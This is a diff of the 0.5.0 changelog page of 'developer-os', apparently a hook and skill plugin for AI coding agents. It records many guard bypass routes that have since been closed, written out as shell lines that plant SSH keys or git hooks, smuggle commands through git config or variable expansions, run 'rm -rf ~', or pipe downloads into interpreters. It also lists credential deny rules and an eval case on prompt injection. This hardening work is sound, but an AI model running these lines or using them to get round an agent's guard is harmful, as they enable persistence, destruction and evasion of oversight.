@@ -18,7 +18,7 @@
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="developer-os documentation">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="dos-source" content="CHANGELOG.md@6c4144087424">
+<meta name="dos-source" content="CHANGELOG.md@eb4521212b61">
 <link rel="preload" as="font" type="font/woff2" href="../assets/fonts/ibm-plex-sans-latin-wght.woff2" crossorigin>
 <link rel="stylesheet" href="../assets/site.css">
 </head>
@@ -47,8 +47,21 @@
     <p class="doc-meta"><span>Source: <a href="https://github.com/msolecki/developer-os/blob/main/CHANGELOG.md">CHANGELOG.md</a></span></p>
     <p>This project follows <a href="https://keepachangelog.com/en/1.1.0/">Keep a Changelog</a>.</p>
     <h2 id="unreleased">[Unreleased]</h2>
-    <h3 id="unreleased-added">Added</h3>
+    <h2 id="050---2026-12-18">[0.5.0] - 2026-12-18</h2>
+    <h3 id="050-added">Added</h3>
 <ul>
+<li><code>.github/workflows/no-ai-attribution.yml</code>: a pull request fails its <code>no-ai-attribution</code> job when a commit message
+or the pull request's description carries an AI attribution line (a Claude or Anthropic <code>Co-authored-by</code> trailer, a
+"Generated with Claude" line, a Claude Code link or the robot emoji). It is not a required check (D29 amended
+2026-12-18).</li>
+<li>instruction-review's history definition has an <code>rg</code> probe for commit hashes, ISO dates and past-change phrasing in
+a project's <code>AGENTS.md</code>, <code>CLAUDE.md</code>, <code>.claude/rules/</code>, agents and skills; instruction-review and docs-sync run it,
+and a line ending in <code>&lt;!-- provenance --&gt;</code> is skipped. Each hit is a warning to judge, not a check failure;
+<code>tests/instruction-review-probes.test.sh</code> covers it.</li>
+<li>The project template's <code>AGENTS.md</code> guidance: cap output length only when a format or UI requires it, an approval
+gate that allows targeted edits, and paths in project agents and skills that must exist.</li>
+<li><code>.github/CODEOWNERS</code> also owns <code>/.github/</code>, <code>/scripts/</code>, <code>/.skill-scanner.yaml</code>, <code>/.agnix.toml</code> and
+<code>/.gitleaks.toml</code>, so a change to CI or a gate config is reviewed by the maintainer (D39 amended 2026-12-11).</li>
 <li><code>.claude/settings.json</code>, the tracked project settings for agents that run in this repository: <code>permissions.deny</code>
 for <code>Read(**/.env*)</code>, <code>Read(**/*.pem)</code> and <code>Read(**/*.key)</code>. No sandbox: it denied <code>gh</code> and git over SSH their
 credentials, which open-pr, merge-when-green and the release need.</li>
@@ -59,10 +72,74 @@ CI-only and pinned like skill-scanner (<code>scripts/pip-audit-requirements.in</
 rules for using them.</li>
 <li>The Skill docs stage of <code>scripts/check.sh</code>: a skill without its <code>### &lt;name&gt;</code> section in the skills reference, or
 without a link in the functional specification, fails the check.</li>
-<li>Eval case <code>implement-backlog-whole-gate-check</code> (140 cases).</li>
+<li>Eval case <code>implement-backlog-whole-gate-check</code>.</li>
+<li>Eval case <code>injection-session-retro</code> (141 cases): an instruction in a test log never becomes a proposed rule.</li>
+<li><code>scripts/eval-mutate.py</code>: a mutation check of one eval case in one command, a free dry run (the diff and the
+command) by default and a paid run in a scratch copy with <code>--run</code>; the Evals stage warns for a <code>release</code> case
+whose Mutation column does not say <code>detected</code>.</li>
+<li><code>eval-summary.py</code> keeps <code>allPass</code> per case, and <code>--diff</code> fails a negative or injection case that loses it, even
+inside the score threshold.</li>
+<li>The guard asks before an edit or a Bash write of a <code>middleware</code>, <code>auth</code> or Next.js <code>proxy</code> code file or a path
+under <code>auth/</code>, <code>authentication/</code> or <code>middleware/</code>, matched relative to the project root and without case (rule
+<code>auth-path</code>), and adds a notice when a test, lint or check run is piped into tail, head or grep without
+<code>set -o pipefail</code>.</li>
+<li>skill-usage <code>--outcomes</code>: per skill, the user's corrections, <code>git revert</code> runs and the first <code>gh pr checks</code>
+result after its calls, as context beside the call counts.</li>
+<li>setup-check asks the model whether the core rules' heading is in its context, the one sign they loaded.</li>
+<li>Docs: reference pages for agents, output styles, rules and templates, each with its site page; the conventions
+reference now covers hooks, shell scripts, check stages, skills, agents, site pages and Markdown docs.</li>
+<li><code>scripts/site-page.py</code>: renders a doc's page under <code>site/docs/</code> from its Markdown, with a fresh <code>dos-source</code> hash,
+keeping an existing page's chrome, description and pagination; <code>tests/site-page.test.sh</code> covers it.</li>
+<li>skill-usage <code>--vault</code> prints <code>vault-list</code>: sessions given the brain-index list in the last 30 days, those of them
+that read a vault note, and the notes read on the list and off it (D30 amended 2026-12-10).</li>
+<li>brain-index names the missing slug line: when <code>_Context.md</code> has no valid <code>Vault project slug:</code> line while the vault
+holds <code>PROJECTS/&lt;repository directory&gt;.md</code>, the session gets two lines naming the hub and the line to add instead of
+nothing. The project template's <code>_Context.md</code> says the hook reads that line.</li>
+<li>patterns names vault notes at the edit: at a file's first edit in a session, up to 2 of the project's notes whose
+file name, tags, summary or <code>refs:</code> match the file's path, once per note per session, with an unreviewed note's path
+only; <code>DEVELOPER_OS_BRAIN_INDEX=off</code> turns it off with the list (D30 amended 2026-12-10).</li>
+<li>The briefs of implement-backlog, parallel-lanes and code-review carry a <code>Vault notes that bear on this item:</code> line,
+so a subagent starts with the notes its dispatcher read.</li>
+<li><code>plugin/hooks/_vault.py</code>, the vault reading brain-index and patterns share (D2 amended 2026-12-10).</li>
+<li>Hook <code>brain-nudge.py</code> (<code>PreToolUse</code> on <code>Agent|Task|Workflow</code>): with a configured vault, the first agent or workflow
+dispatch of a session whose transcript shows no brain-search run gets one reminder to run brain-search and name the
+notes in the subagents' briefs; patterns gives the same reminder at a plan written under <code>docs/plans/</code>, once per
+session across both; <code>DEVELOPER_OS_BRAIN_INDEX=off</code> turns it off (D30 amended 2026-12-11, #215).</li>
 </ul>
-    <h3 id="unreleased-changed">Changed</h3>
+    <h3 id="050-changed">Changed</h3>
 <ul>
+<li>Hook changes: <code>_devos.py</code>, <code>brain-index.py</code>, <code>capture-nudge.py</code>, <code>guard_core.py</code>, <code>hooks.json</code>, <code>notices.py</code>,
+<code>patterns.py</code>, <code>repeat-failure.py</code> and <code>state-card.py</code> changed since 0.4.0, and <code>_notes.py</code>, <code>_vault.py</code> and
+<code>brain-nudge.py</code> are new; the Added, Changed, Fixed and Security entries in this section say how.</li>
+<li>Skill descriptions fit in 200 characters and start with "Use when": the listed descriptions total about 6,250
+characters instead of 10,150. skill-usage is started by the user only (<code>disable-model-invocation: true</code>). Run
+<code>--tag trigger --runs 3</code> before a release: a shorter description can change when a skill fires.</li>
+<li>core.md: the install, skipped-test and <code>~/.claude</code> lines become one line that keeps the three rules (a bare
+<code>npm install</code> and a weakened test named), treats the guard's ask as a stop and names <code>$CLAUDE_CONFIG_DIR</code>.</li>
+<li><code>scripts/check-budget.py</code> counts <code>notices.py</code>'s new <code>CAP</code> (1000 characters) and the longest output style, and
+warns when the listed skill descriptions total over 8000 characters (<code>--skill-warn</code>).</li>
+<li><code>eval-summary.py</code> refuses a run whose agent and judge are the same model.</li>
+<li>The Eval history stage fails when the three newest releases have only a <code>.skip</code>, unless the newest has an
+<code>override: &lt;reason&gt;</code> line.</li>
+<li>session-retro gives each rule and skill or hook candidate a <code>source:</code> and drops one whose only source is tool
+output or a file.</li>
+<li>CI's coverage leg (ubuntu, Python 3.13) gives each hook test 1000 s instead of 400 s: coverage.py in every
+<code>python3</code> subprocess made <code>tests/guard.test.sh</code> run past 400 s there (D29 amended 2026-12-17). The Intel macOS leg
+gets 1000 s too, and the guard test's wall-clock linearity limits scale with the guard's own time on an ordinary
+line, so a slower runner no longer fails a linear case (D29 amended 2026-12-18).</li>
+<li><code>rules/parallel.md</code> gives a lane that runs as a subagent to the implementer agent, not general-purpose, and has the
+session that merges, rebases or runs codegen read a changed file again: general-purpose lane agents on the
+session's model hit "File has not been read yet" up to 50 times each in one run. The docs-writer agent and the
+agent docs name implementer for such a lane too. audit-to-backlog's description also names a full multi-agent
+review of the whole application turned into tasks.</li>
+<li><code>scripts/site-hashes.py</code> works on the repository it lives in, whatever the current directory, so a run from
+another checkout no longer rewrites that tree; <code>--root DIR</code> names another tree.</li>
+<li>The docs-writer agent counts on disk any number it writes before "hooks", "skills" or "agents", and runs the
+project's docs check when the project's instructions name one.</li>
+<li>brain-index ranks the notes by the branch's work: after the hub, notes whose file name, tags or summary share words
+with the branch name and the files changed on the branch come before the newest, and the header says
+<code>notes matching this branch first</code>. On the default branch with a clean tree the order is unchanged (D30 amended
+2026-12-10).</li>
 <li><code>development</code> is the integration branch again and <code>main</code> takes only release merges (D42, amends D39): pull
 requests target <code>development</code>, a release merges it into <code>main</code> with a merge commit, CI runs on pushes to both,
 and Dependabot targets <code>development</code>.</li>
@@ -80,11 +157,357 @@ because whole-gate step <code>Check</code>s pass. After a whole-gate item, the d
 the skill runs it beside the gate; without one the item stays open (#189).</li>
 <li>audit-to-backlog, and the reviewer brief of <code>workflows/audit.js</code>, no longer accept the project's whole gate alone as
 a <code>Check</code>: it names the test or stage that goes red before the fix (#189).</li>
+<li>CI installs Claude Code with <code>npm ci --ignore-scripts</code> from <code>scripts/claude-code/package-lock.json</code>, which pins the
+package and each native optional package by SHA-512 integrity, like every other CI tool; the Versions stage reads
+the pin from <code>scripts/claude-code/package.json</code> and fails a workflow that installs it any other way (CI-05).</li>
 </ul>
-    <h3 id="unreleased-fixed">Fixed</h3>
+    <h3 id="050-fixed">Fixed</h3>
 <ul>
+<li>The release eval of 0.5.0 found five weak cases; each is fixed at its cause:
+<ul>
+<li>fix-pr's description names "fix the code review findings" and a findings file again, and parallel-lanes' names
+"integrate the lanes": the shorter descriptions had stopped both skills from firing on those requests.</li>
+<li><code>plugin/workflows/audit.js</code> is named <code>audit-workflow</code>: as <code>audit-to-backlog</code> it shadowed the skill of that name,
+so invoking the skill loaded the workflow stub instead of <code>SKILL.md</code>. audit-to-backlog's report names the backlog
+path and gives each top finding its ID, priority and <code>file:line</code>.</li>
+<li>implement-backlog skips the fast-forward when the batch ran on its base itself, and a run started on a protected
+branch never checks it out again (a run fast-forwarded <code>main</code>); its report gives one line per item, an L item
+stopped at its plan as <code>&lt;ID&gt; · REVIEW</code>.</li>
+<li>brain-capture puts <code>[REDACTED]</code> where the value stood instead of dropping it.</li>
+<li>The <code>brain-capture-decision</code>, <code>brain-capture-redacts</code>, <code>brain-capture-redacts-pii</code>,
+<code>trigger-brain-capture-paraphrase</code> and <code>trigger-pl-brain-capture</code> cases grade the proposed note in the reply and
+check that nothing is written before the approval D4 requires since 2026-12-09.</li>
+</ul>
+</li>
+<li>The first run of the <code>--tag trigger</code> cases found that most conventions skills never fired on a coding request (0 of
+3 runs for defensive-coding, error-handling, monitoring, web-framework and testing; the v0.4.0 descriptions fired no
+more often). Their descriptions now say "Use when about to write …; load it first"; the trigger suite then passed 23 of 26 cases
+(run 2026-12-18T12-19-39-295Z), the misses a skill firing in 1 or 2 of 3 runs;
+brain-capture's names "hang on to this" and fix-pr's "a teammate's notes". The comments, error-handling, monitoring
+and web-framework trigger cases graded only an <code>Edit</code> or a Write <code>content</code>, so they missed the same change made with
+<code>Write</code> or a Bash heredoc, or matched skill text the agent had read; their graders now match only text the agent
+wrote. <code>trigger-fix-pr-paraphrase</code> accepts "<code>&lt;=</code> to <code>&lt;</code>" as naming the bound, and <code>trigger-open-pr-paraphrase</code>
+expects the push open-pr's step 4 makes without a question when the request names it. merge-when-green, stopped
+at a <code>BLOCKED</code> PR, no longer offers to merge past the block on request.</li>
+<li>Guard, GUARD-18: a single-quoted part of a redirect or <code>cd</code> target is read as part of the path, so
+<code>echo k &gt;&gt; ~/'.ssh'/authorized_keys</code>, <code>echo x &gt; '.git/hooks/pre-commit'</code> and <code>cd ~/'.ssh'; echo k &gt;&gt; authorized_keys</code>
+ask like their unquoted forms; a <code>&gt;</code> inside single quotes is still no redirect.</li>
+<li>Guard, GUARD-19: every short-option cluster test is linear, so a 100 KB word such as <code>sh -ccc…c1</code> or
+<code>git commit -nnn…n1</code> is read in well under a second instead of running past the 10 s hook timeout, which fails open.</li>
+<li>Guard: a chain of command positions (<code>eval eval … x</code>) is scanned in linear time, since the install, infra, publish
+and test-file checks read the command name before the words after it, and a line of many empty segments (<code>;;;…</code>)
+skips each one; the GUARD-14 symlink-farm test builds a line long enough on Linux's short temp path too.</li>
+<li>Guard, GUARD-20: zsh's allexport spellings <code>zsh --all-export</code> (a long option name read without case, <code>-</code> or <code>_</code>),
+<code>emulate sh -o allexport</code> and <code>setopt -m 'allex*'</code> (patterns) turn allexport on, so a later program variable asks.</li>
+<li>Guard, GUARD-12 and GUARD-16: a program variable whose value is a command substitution or a variable
+(<code>GIT_SSH_COMMAND=$(cat f) git fetch</code>) asks instead of reading as empty, and <code>--upload-pack</code>, <code>--receive-pack</code>,
+<code>--exec</code> and <code>clone -u</code> ask like a program key; a program config key asks with any value, an inert one included
+(<code>git -c core.pager=cat log</code>, <code>git config pager.log false</code>), and a bare word <code>HOME</code> is no longer read as the home
+directory (on a line with no <code>$</code> or backquote).</li>
+<li>Guard, GUARD-13: allexport is read by its polarity, so <code>set +o noallexport</code>, <code>setopt +o noallexport</code>, <code>unsetopt +a</code>,
+<code>unsetopt +o allexport</code>, <code>zsh +o noallexport -c …</code>, <code>SHELLOPTS=allexport bash -c …</code> and <code>export SHELLOPTS=allexport</code>
+ask like <code>set -a</code>. <code>readonly -x GIT_SSH_COMMAND=…</code>,
+<code>export $V=…</code> with <code>V=GIT_SSH_COMMAND</code>, <code>export ${A}_COMMAND=…</code> with <code>A=GIT_SSH</code> and <code>set -a; printf -v $N …</code> with
+<code>N=GIT_SSH_COMMAND</code> ask too. A <code>${NAME:=v}</code> in the middle of a word (<code>r${GIT_ASKPASS:=m} -rf ~</code>,
+<code>git pu${VISUAL:=sh} -f origin x</code>) and zsh's <code>${GIT_PAGER::=rm} -rf ~</code> read as the value they assign. A directory of the stack named in an operand (<code>cd ~/.ssh; cd /tmp; cp x ~1/authorized_keys</code>)
+is read in each directory entered so far, as it already was in a redirect. The directory stack keeps its newest
+entries (<code>cd -</code> and <code>~-/f</code> after 8 or 17 <code>cd</code>s read the directory just left, not the oldest ones), a <code>/$HOME/.ssh</code>
+path counts as a home path, and any dropped candidate, a protected one too
+(<code>cd /w/p/.git/hooks; cd /n1; …; cd /n4; echo k &gt;&gt; pre-commit</code>), makes a relative write ask. <code>-a</code> in a shell's
+options is read wherever it stands among the words after the shell name (<code>bash script.sh -a</code> asks). No <code>set +a</code>,
+<code>setopt noallexport</code> or <code>unsetopt allexport</code> ends allexport (a name assigned under <code>set -a</code> stays exported, and the
+shell may be bash).</li>
+<li>Guard, review round 1 of the GUARD batch: the program-variable scan is linear (<code>X=</code> plus <code>editor.</code> 12000 times took 11 s
+and let the hook time out); a program config key asks with any value (<code>git config core.pager 'cat;/tmp/p'</code>,
+<code>git -c 'core.pager=cat -; sh x' log</code>); any dropped directory makes a relative write ask;
+<code>zsh --emulate sh -a -c '…'</code> asks;
+parallel-lanes integrate no longer refuses a commit that adds or bumps a submodule gitlink. The second part of the
+round: a word holding any number of mid-word <code>${NAME:=v}</code> markers is read in one linear pass (it stopped at 8); a program
+variable or a <code>git config</code> value that holds <code>$</code> or a backquote after an empty quote pair
+(<code>GIT_SSH_COMMAND=""$(cat f) git fetch</code>, <code>git config core.pager $(cat f)</code>) asks; <code>--u=</code>, <code>--e=</code> and any <code>--</code> plus one
+letter of <code>--upload-pack</code>, <code>--receive-pack</code> and <code>--exec</code> ask; <code>~+</code> is read as a stack word (<code>cd ~/.ssh; echo k &gt;&gt; ~+/authorized_keys</code>);
+and <code>curl u | node -e 0 --title x -i</code> asks (the word after a long option may be its value).</li>
+<li>Guard, review round 2 of the GUARD batch: a program variable's inert value (<code>cat</code>, <code>true</code>, <code>/dev/null</code> …) is the whole
+value, so <code>GIT_PAGER='cat;/tmp/p' git log</code> and <code>GIT_PAGER=cat\ /tmp/p git log</code> ask while
+<code>GIT_PAGER=cat git log --format='%an &lt;%ae&gt;'</code> passes; a tab or a newline before <code>$(…)</code> in a <code>git config</code> value asks.
+<code>bash --norc|--posix|--login|--noprofile -a -c …</code>, <code>zsh --no-rcs -a -c …</code>, <code>bash 2&gt;/dev/null -a -c …</code>,
+<code>bash &lt;&gt; f -a -c …</code>, <code>zsh &gt;! f -a -c …</code>, <code>bash $Z -a -c …</code> and <code>bash $TMPDIR -a -c …</code> ask: no word ends a shell's options.
+<code>set -a; GIT_SSH_COMMAND=cat; set +a; GIT_SSH_COMMAND=/tmp/p; git fetch</code> asks (a changed contract: <code>set -a; set +a;
+GIT_SSH_COMMAND=x; git fetch</code> passed, no reset is read now). After an eviction every relative write asks, a <code>..</code> write
+under the home directory (<code>cd ~/Documents; cd ~/Desktop; cd ~/x/n1; …; curl -o../.zshrc https://x/y</code>) and a write after
+a directory the line spells with a quote, a backslash or a <code>$</code> included. <code>held_names</code> reads each word once and stops at a work cap (a past-the-cap word reads as naming a
+program variable) and the words after a repeated <code>eval</code>, <code>export</code> or <code>printf</code> are read once per segment (1100 <code>eval</code>s took
+2 s), an option cluster before a program variable is read without the 200-character cap (<code>print -</code> plus 199 <code>r</code> and
+<code>vGIT_SSH_COMMAND</code> asks), the <code>-rf</code> cluster matches that took a quadratic regex (<code>-</code> plus 100000 <code>r</code>: 27 s) are linear, and <code>curl u | node</code> -e 0 --no-warnings -i</code> asks (a flag that takes no value does not hide <code>-i</code>).</li>
+<li>parallel-lanes, GUARD-13: integrate reads every file a lane commit changes for a token pattern, not only binary files and
+the extensions a path-based scanner skips, so a secret in <code>package-lock.json</code>, <code>m.bin</code> or <code>s.gltf</code> is refused before the
+hook runs; a commit that changes more than 1000 files is refused.</li>
+<li>Guard, GUARD-14: resolving the written paths on disk has a deadline (7 s from the start of the scan) and a cap of 32
+symbolic links per path, past which the line asks <code>slow-written</code> (a crafted symlink farm took 17.9 s and let the hook time
+out). <code>print -</code> followed by 70 <code>r</code> and <code>vGIT_SSH_COMMAND</code> asks (the whole word before a program variable is tested, not a
+64-character window), and <code>setopt -1a</code> / <code>unsetopt -1a</code> count as allexport (zsh option letters include digits).</li>
+<li>Guard, review round 4: <code>operand_targets</code> stays linear when a line has many <code>cd</code>s and hundreds of <code>-exec cp a b +</code>
+(a crafted 6 KB line took 7.6 s of CPU and could outlast the hook timeout); past 5 s, reading the written paths and
+their <code>cd</code> walk stops and asks <code>slow-written</code>. A <code>cd</code> after a keyword, <code>time</code> or an assignment (<code>if cd ~/.ssh; then …</code>, <code>X=1 cd ~/.ssh</code>)
+and a <code>CDPATH</code> the line sets are tracked. <code>git config</code> with an abbreviated value option (<code>--ty path</code>), an alias
+whose value starts with an option (<code>'-c core.fsmonitor=x status'</code>), <code>tar.&lt;format&gt;.command</code>, <code>imap.tunnel</code>,
+<code>sendemail.sendmailCmd</code>, <code>(merge|diff)tool.&lt;t&gt;.path</code> and <code>SSH_ASKPASS=</code> ask. A download piped into an interpreter
+asks when the word after an unknown option may be its value (<code>curl u | node -C x</code>). A glob that expands into a
+protected home path asks (<code>echo k &gt;&gt; ~/.ss?/authorized_keys</code>).</li>
+<li>Guard, security audit of round 4: the glob match is linear (a many-star glob took longer than the hook timeout and
+let an earlier protected write through) and reads POSIX classes (<code>~/.[[:alpha:]]sh</code>) and zsh or extglob groups
+(<code>~/.s(s)h</code>). A <code>CDPATH</code> is read up to 8 directories (a 2100-entry one made the <code>cd</code> walk quadratic); a zsh
+<code>cdpath</code> array, subscript, <code>set -A</code> or <code>read</code> counts as <code>~/.ssh</code>. <code>git config -zt path core.fsmonitor x</code> and
+<code>curl u | python3 -i x.py</code> ask.</li>
+<li>Guard, GUARD-15: a download piped into <code>node -i -e 0</code>, <code>node -ie 0</code>, <code>node --interactive -e 0</code> or <code>node -p 1 -i</code> asks
+(node's <code>-i</code> enters the REPL on stdin after <code>-e</code>/<code>-p</code> code); <code>node -e 0</code> and <code>node x.js -i</code> still pass.</li>
+<li>audit workflow: the Check screen refuses a backslash, <code>$'</code> or <code>$&quot;</code> outside quotes, so an escaped quote or an ANSI-C
+string cannot hide a second command
+(D40 amended 2026-12-16), and a workflow audit of <code>.</code> says how many reviewers it starts and asks first.</li>
+<li><code>scripts/run-scrubbed.sh</code>: a run stopped by a signal kills its group 1 s later (was 2 s), so a nested run killed by
+an outer limit ends its own children first.</li>
+<li>CI: the patterns speed test measures CPU time (a loaded <code>macos-15-intel</code> leg failed its 1 s wall-clock limit), and the
+pull request adds no literal gitleaks allow marker (D29 amended 2026-12-16).</li>
+<li>plan-status reads a plan set, a subdirectory of the planning location other than <code>approved/</code> and <code>lanes/</code>, as the
+active plan with its steps counted per file, no longer &quot;no plan&quot; (#223).</li>
+<li>parallel-lanes integrate refuses a lane that adds a binary file (a NUL byte hides a secret from a staged gitleaks scan)
+outside a short list of image and font extensions (compressed archives and PDFs are refused), and scans a file under
+one of those extensions, binary or text, raw and with NULs stripped (UTF-16), for AWS, PEM, GitHub, Slack,
+Anthropic, Stripe live, npm and GitLab token shapes; LANES-03.</li>
+<li>parallel-lanes integrate prints a <code>note:</code> naming the pre-commit framework, lint-staged, <code>git stash --keep-index</code>,
+<code>git checkout-index</code> or <code>git checkout -- .</code> when the base's hook runs one, since it copies lane files to disk first;
+the docs say what the name screen does not cover; LANES-04.</li>
+<li>parallel-lanes refuses an <code>allow</code> or <code>fast_check</code> rule that opens any command through a letter case (<code>Sh</code>, <code>/bin/SH</code>,
+<code>ENV</code>, <code>Xargs</code>), a runner option before the subcommand (<code>pnpm -r exec</code>, <code>npm --prefix . exec</code>, <code>pnpm -w dlx</code>), <code>deno run</code>,
+<code>deno task</code> or <code>deno x</code> with no script after it, <code>uv tool run</code>, or <code>corepack</code>.</li>
+<li>The audit workflow's Check screen accepts a <code>sh</code>, <code>node</code> or <code>python3</code> script operand only when it is plain path
+characters (<code>[A-Za-z0-9._/-]</code>), not absolute and without a <code>..</code> segment: <code>$HOME/x.sh</code>, <code>${OLDPWD}/x.sh</code>, <code>\/tmp/x.sh</code>,
+<code>{/tmp/x.sh,}</code> and <code>tests/\../x.sh</code> expanded out of the repository past the old prefix check.</li>
+<li>The guard asks for a copy, move, link or <code>ditto</code> into a directory that holds protected home files when the source
+lands there under a protected name (<code>cp x/.zshrc ~</code>, <code>cp -R payload/.claude ~/</code>, <code>mv payload/.ssh ~/</code>), for
+<code>bsdtar</code> and <code>gtar</code> with <code>-C ~</code> like <code>tar</code>, and for a <code>tar</code> or <code>unzip</code> without a directory option after <code>cd ~</code>.</li>
+<li>The guard reads a package runner's name (<code>NPX</code>, <code>Bunx</code>, <code>Uv tool run</code>) and a shell fed by a pipe (<code>| SH</code>, <code>| fish</code>,
+<code>| mksh</code>, <code>| tcsh</code>) in any case, as the filesystem and the shell on macOS do.</li>
+<li>The guard's git-config rule also asks for the other keys that make git run a program (<code>include.path</code>,
+<code>credential.&lt;url&gt;.helper</code>, <code>gpg.&lt;fmt&gt;.program</code>, <code>diff.&lt;d&gt;.textconv</code>, <code>merge.&lt;d&gt;.driver</code>, <code>core.gitProxy</code>,
+<code>remote.&lt;r&gt;.uploadpack</code>, <code>mergetool.&lt;t&gt;.cmd</code>, <code>interactive.diffFilter</code>, a <code>!</code> <code>submodule.&lt;n&gt;.update</code>, and the rest)
+in <code>git config</code>, <code>-c</code> and <code>GIT_CONFIG_KEY_&lt;n&gt;</code>, and for a leading <code>GIT_SSH_COMMAND=</code>, <code>GIT_PAGER=</code>,
+<code>GIT_CONFIG_GLOBAL=</code> or a like variable before a git command; an inert value (empty, <code>cat</code>, <code>less</code>, <code>more</code>,
+<code>true</code>, <code>false</code>, <code>/dev/null</code>) does not ask, so <code>GIT_PAGER=cat git log</code> passes.</li>
+<li>The guard's git-config rule decides read or write from the options before the key: <code>-l</code>, <code>-e</code> or <code>--get</code> inside the
+value (<code>git config core.pager "/tmp/p -l"</code>) no longer lets a program-running key through.</li>
+<li>The <code>hooks</code> job runs each test under <code>scripts/run-scrubbed.sh</code> (400 s) and prints the logs of every expected test
+when the step ends or is cancelled; a test that hung or never started is named as a failure.</li>
+<li>The audit workflow reviews at most 12 top-level directories (groups times directories reviewers were unbounded) and
+refuses a directory name outside <code>[A-Za-z0-9._@+/-]</code>; both go to <code>notCovered</code>.</li>
+<li><code>scripts/run-scrubbed.sh</code> sends SIGKILL to the command's group once the child is reaped after the limit (a grandchild
+that ignored SIGTERM survived), and SIGINT, SIGTERM or SIGHUP to the runner now stop the group and exit 130, 143, 129.</li>
+<li><code>patterns.py</code> takes its state directory from <code>_devos.data_dir("patterns")</code> and the session id check from
+<code>_devos.valid_sid</code>, so a read-only or non-directory <code>TMPDIR</code> or <code>CLAUDE_PLUGIN_DATA</code> leaves the hook silent instead
+of raising and writing a crash record on every edit (HOOKS-15).</li>
+<li>Guard: a command name is compared in lower case, so <code>RM -rf src</code>, <code>GIT reset --hard</code> and <code>/bin/Rm</code> ask on a
+case-insensitive volume as their lower-case forms do, and <code>_devos.in_session_repo()</code> compares a <code>CLAUDE_CONFIG_DIR</code>
+with the repository without case (GUARD-04).</li>
+<li>Guard: the vault lookup is <code>_devos.vault_path()</code> (which takes the hook input's cwd) instead of a second copy, so a
+FIFO planted as the user-level <code>settings.json</code> or <code>CLAUDE.md</code> no longer blocks the hook until its timeout (HOOKS-09).</li>
+<li>Hooks: one <code>_devos.backlog_paths()</code> reads the <code>Backlog:</code> lines for the state card, the guard's plan files and the
+plan reminder of <code>patterns.py</code>: a backtick-wrapped entry no longer makes the state card name the backlog as the
+newest plan, and a differently named backlog no longer triggers the brain-search reminder (HOOKS-10).</li>
+<li>Hooks: the <code>curl | sh</code> rule of <code>patterns.py</code> looks at most 300 characters between <code>curl</code>/<code>wget</code> and the pipe, so a
+240 KB line of repeated <code>curl</code> no longer holds the edit for the hook timeout (HOOKS-05).</li>
+<li>Hooks: the <code>yaml.load(</code> rule of <code>patterns.py</code> stays silent for a call that passes a Safe loader after a nested call,
+such as <code>yaml.load(open(p), Loader=yaml.SafeLoader)</code> (HOOKS-14).</li>
+<li>Hooks: brain-nudge no longer crashes on a <code>subagent_type</code> that is a list or an object; it checks for a string before
+the look-up test (HOOKS-11).</li>
+<li>Hooks: capture-nudge reads its marker only from the directory <code>_devos.data_dir</code> returned (owned, not a link), the
+directory it already wrote to; a planted marker elsewhere cannot set its counters (HOOKS-12).</li>
+<li>parallel-lanes starts every lane with <code>core.hooksPath</code> forced to <code>/dev/null</code> (<code>GIT_CONFIG_COUNT</code>/<code>KEY_n</code>/<code>VALUE_n</code>),
+so a hook config a lane wrote (<code>.pre-commit-config.yaml</code>, <code>lefthook.yml</code>, <code>.lintstagedrc*</code>) does not run on its
+allowed <code>git commit</code>; the lane still runs the fast check itself.</li>
+<li>parallel-lanes refuses an <code>allow</code> or <code>fast_check</code> rule with a wildcard package-runner subcommand (<code>Bash(pnpm *:*)</code>,
+<code>npm *</code>, <code>yarn *</code>), as it already refused <code>Bash(npm:*)</code>.</li>
+<li>parallel-lanes refuses <code>deno eval</code> and <code>deno repl</code> as a <code>fast_check</code> or <code>allow</code> command, like <code>node -e</code>;
+<code>deno task test</code> stays allowed.</li>
+<li>skill-usage <code>--asks</code> reads the per-user <code>/tmp</code> guard log only from this user's own real (not symlinked) directories,
+opens only regular files, and replaces control characters in a rule, as the hooks and setup-check treat that log; a
+planted log can no longer steer which guard rule you quiet.</li>
+<li>skill-usage <code>--listing</code> and <code>--preloaded</code>, which report only the last 30 days, skip transcripts last written before
+that window instead of reading every transcript ever; the all-time modes and <code>--vault</code> read them all as before.</li>
+<li>brain-compile, with more than one earlier compiled note on a topic (a <code>-compiled-2</code> note exists), takes the one with
+the latest <code>updated</code> date as the note to refresh and names the others as earlier compiles, or asks on a tie.</li>
+<li>pr-cycle without an open PR takes its base from the integration branch <code>AGENTS.md</code> or <code>_Context.md</code> names, else the
+<code>origin/HEAD</code> target, else asks, as open-pr does; before, it merged <code>origin/HEAD</code> alone.</li>
+<li>docs-sync's template-residue probe also reports the project template's placeholders that sit in command and date
+lines (<code>&lt;lint, types and tests</code>, <code>&lt;the whole test suite</code>, <code>&lt;YYYY-MM-DD&gt;</code>, <code>&lt;Setting or pattern&gt;</code>,
+<code>&lt;Decision title&gt;</code>, <code>&lt;Work on area X&gt;</code>, <code>&lt;mistake and the correct</code>).</li>
+<li>implement-backlog briefs and the implementer agent require every claimed check to quote the <code>exit=</code> line the command
+printed (or the check's own summary line), never a background notification's exit code, which is the trailing
+<code>echo</code>'s.</li>
+<li>implement-backlog triage, plan-backed items and the implementer agent count a name-filtered vitest or jest <code>-t</code> run
+that exits 0 with all tests skipped as red when its test file exists and lacks the named test; they no longer
+attribute &quot;no tests found&quot; to it.</li>
+<li>The Imports stage reads a command built with an f-string, <code>%</code> or <code>.format</code>: <code>os.system(f&quot;curl {u}&quot;)</code> no longer
+passes the D2 no-network rule.</li>
+<li>CI: each <code>hooks</code> leg runs the non-guard tests side by side (<code>xargs -P</code>, one per CPU) with a log per test and every
+failure named, after <code>tests/guard.test.sh</code> alone; the coverage leg still combines the per-process data files (D29
+amended 2026-12-11).</li>
+<li><code>tests/og-render.test.sh</code> covers <code>scripts/og/render.py</code>: <code>find_browser()</code> with a <code>CHROME</code> override and with no
+browser, the home card's headline against the landing page's <code>&lt;h1&gt;</code> and <code>og:image:alt</code>, and a run against a stub
+browser. It runs in the check job only (<code>check_only</code> in <code>scripts/check.sh</code>).</li>
+<li><code>scripts/site-page.py</code> writes a raw <code>&quot;</code> in code as <code>&amp;quot;</code> (a regenerated development.html no longer needs a hand
+edit to pass the Site stage) and refuses a source with a mermaid diagram or a code block nested in a list item, or a
+page whose <code>&lt;main&gt;</code> holds an svg or style it would drop.</li>
+<li>The Counts stage lists every stale count in one failure instead of stopping at the first, so adding a hook no
+longer takes one full check run per file.</li>
